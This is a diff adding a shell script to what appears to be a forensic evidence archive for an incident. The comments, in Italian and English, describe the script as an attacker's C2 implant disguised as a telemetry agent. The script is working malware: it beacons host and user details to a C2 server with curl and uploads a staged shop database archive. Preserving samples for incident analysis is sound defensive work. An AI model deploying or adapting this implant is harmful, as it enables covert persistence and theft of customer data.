@@ -1,0 +1,36 @@
+#!/bin/sh
+# ============================================================================
+# REPERTO - caso INC-2026-1207.
+# Impianto (implant) di beaconing C2 lasciato dall'attaccante, camuffato da
+# agente di "telemetria". Lanciato ogni 5 minuti dal timer systemd omonimo.
+# Ad ogni esecuzione: contatta l'host C2 (vedi agent.conf), si identifica con
+# agent.key e, se trova dati in staging, li invia (esfiltrazione sul canale C2).
+#
+# EVIDENCE ONLY - inerte: questa copia forense NON ha rete, NON esegue nulla,
+# il timer/daemon NON e avviato. NON reintrodurre su sistemi reali.
+# EVIDENCE ONLY - inert: no network, nothing runs, the timer is NOT started.
+# do NOT reintroduce on real systems.
+# ============================================================================
+CONF=/etc/sync-telemetry/agent.conf
+KEY=/etc/sync-telemetry/agent.key
+STAGE=/var/tmp/.sys-cache/.stage
+
+. "$CONF"                      # definisce C2 e INTERVAL
+AGENT_ID=$(cat "$KEY")        # identificatore dell'agente presso il C2
+
+# check-in periodico (beacon)
+curl -fsS -m 20 -A "sync-agent/1.4" \
+     -H "X-Agent: ${AGENT_ID}" \
+     -X POST "http://${C2}/v1/checkin" \
+     --data-binary @- <<EOF >/dev/null 2>&1
+host=$(hostname) uid=$(id -u) up=$(cut -d. -f1 /proc/uptime)
+EOF
+
+# se c'e un archivio in staging, esfiltralo sul canale C2 e poi puliscilo
+if [ -f "${STAGE}/shop-db.tgz" ]; then
+    curl -fsS -m 120 -A "sync-agent/1.4" \
+         -H "X-Agent: ${AGENT_ID}" \
+         -X POST "http://${C2}/v1/upload" \
+         --data-binary @"${STAGE}/shop-db.tgz" >/dev/null 2>&1
+fi
+exit 0
